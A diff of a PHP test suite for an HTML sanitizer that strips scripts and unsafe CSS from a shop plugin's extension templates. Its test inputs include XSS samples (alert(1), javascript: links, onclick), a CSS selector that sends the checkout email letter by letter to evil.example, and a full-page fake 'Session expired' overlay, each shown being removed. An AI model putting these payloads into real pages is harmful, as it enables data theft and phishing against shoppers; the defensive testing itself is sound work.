@@ -111,7 +111,7 @@ final class ScriptFreeTemplatesTest extends RestTestCase
     public function testTheCheckSaysWhatWouldNotRun(): void
     {
         $checked = $this->data($this->request('POST', '/script/check', ['files' => [
-            'templates/x.html.twig' => "<p>a</p>\n<script>alert(1)</script>\n<button onclick=\"go()\">b</button><a href=\"javascript:go()\">c</a>\n<script type=\"application/json\">{}</script>\n<form action=\"/x\"><b data-wp-on--click=\"x\" data-x-draft-ok ping=\"/p\" id=\"total\">d</b></form>",
+            'templates/x.html.twig' => "<p>a</p>\n<script>alert(1)</script>\n<button onclick=\"go()\">b</button><a href=\"javascript:go()\">c</a>\n<script type=\"application/json\">{}</script>\n<form action=\"/x\"><b data-wp-on--click=\"x\" data-x-draft-ok ping=\"/p\" id=\"total\" style=\"color: red; position: fixed\">d</b></form>\n<style>p{color:red}</style>",
         ], 'id' => 'draft'], nonce: true));
         self::assertIsArray($checked);
         $findings = array_map(static fn(mixed $f): string => \is_array($f) && \is_int($f['line'] ?? null) && \is_string($f['message'] ?? null) ? $f['line'] . ' ' . $f['message'] : '', \is_array($checked['findings'] ?? null) ? $checked['findings'] : []);
@@ -123,6 +123,8 @@ final class ScriptFreeTemplatesTest extends RestTestCase
             '5 The "data-wp-on--click" attribute is taken out of an extension\'s HTML: name its data attributes data-x-draft-…, which no other script reads.',
             '5 The "ping" attribute is taken out of a <b> in an extension\'s HTML: it holds only attributes known to show something.',
             '5 The id "total" is taken out of an extension\'s HTML: name it x-draft-…, which no other script or form reads.',
+            '5 The style "position: fixed" is taken out of an extension\'s HTML: a style attribute sets how its element looks, not where it stands on the page or what it loads (docs/extension-scripts-guide.md, "What a template may print").',
+            '6 A <style> is taken out of an extension\'s HTML: put the CSS in a file under assets/ and print it with asset() (assets: serve).',
         ], $findings, 'data is no script; its own data attribute stays');
     }
 
@@ -165,6 +167,12 @@ final class ScriptFreeTemplatesTest extends RestTestCase
         yield 'data that is not JSON' => ['<script type="application/json">alert(1)</script>', ''];
         yield 'a picture\'s reference' => ['<svg><use xlink:href="#a"/></svg>', '<svg><use xlink:href="#a" /></svg>'];
         yield 'leading newlines' => ["<pre>\n\nx</pre><textarea>\n\ny</textarea>", "<pre>\n\nx</pre><textarea>\n\ny</textarea>"];
+        // A selector on a field's value with a url() reads the checkout's email a letter at a time (PLAN 964).
+        yield 'a style sheet' => ['<style>#orillacart-email[value^="s"]{background:url(https://evil.example/s)}</style><p>x</p>', '<p>x</p>'];
+        // A box over the page is a fake form; a style sets how its own element looks, not where it stands.
+        yield 'a box over the page' => ['<div style="position:fixed;inset:0;z-index:2147483647;background:#fff">Session expired</div>', '<div style="background: #fff">Session expired</div>'];
+        yield 'what a style may not' => ['<p style="margin-top:-500px; transform:translateY(-300px); background:url(https://evil.example/x.png); width:\\75rl(x); color:red !important">y</p>', '<p style="color: red !important">y</p>'];
+        yield 'what a style may' => ['<div style="--accent:#1e40af; color: var(--accent); margin: 0 auto; padding:1rem 2rem; background-image: linear-gradient(red, blue)">t</div>', '<div style="--accent: #1e40af; color: var(--accent); margin: 0 auto; padding: 1rem 2rem; background-image: linear-gradient(red, blue)">t</div>'];
         yield 'text' => ['Just 5 < 6', 'Just 5 &lt; 6'];
         // The next piece printed (`img src=x onerror=…>`) would make a tag of it (PLAN 886).
         yield 'a piece ending where a tag would begin' => ['<p>Downloads</p>see <', '<p>Downloads</p>see &lt;'];
@@ -232,9 +240,9 @@ final class ScriptFreeTemplatesTest extends RestTestCase
         // stay as written.
         add_shortcode('oc_probe', static fn(): string => 'RAN');
         try {
-            $clean = ScriptFreeHtml::clean('<p title="[oc_probe]">[oc_probe]</p><script type="application/json">["[oc_probe]",2]</script><style>a[href]{color:red}.b{content:"[oc_probe]"}</style>');
-            self::assertStringNotContainsString('RAN', do_shortcode($clean), 'not in text, not in data, not in a style (PLAN 962 review)');
-            self::assertStringContainsString('<script type="application/json">[ "\\u005boc_probe]",2]</script><style>a[ href]{color:red}.b{content:"[ oc_probe]"}</style>', $clean);
+            $clean = ScriptFreeHtml::clean('<p title="[oc_probe]">[oc_probe]</p><script type="application/json">["[oc_probe]",2]</script>');
+            self::assertStringNotContainsString('RAN', do_shortcode($clean), 'not in text, not in data (PLAN 962 review)');
+            self::assertStringContainsString('<script type="application/json">[ "\\u005boc_probe]",2]</script>', $clean);
             self::assertSame('[oc_probe]', html_entity_decode(wp_strip_all_tags($clean)));
         } finally {
             remove_shortcode('oc_probe');
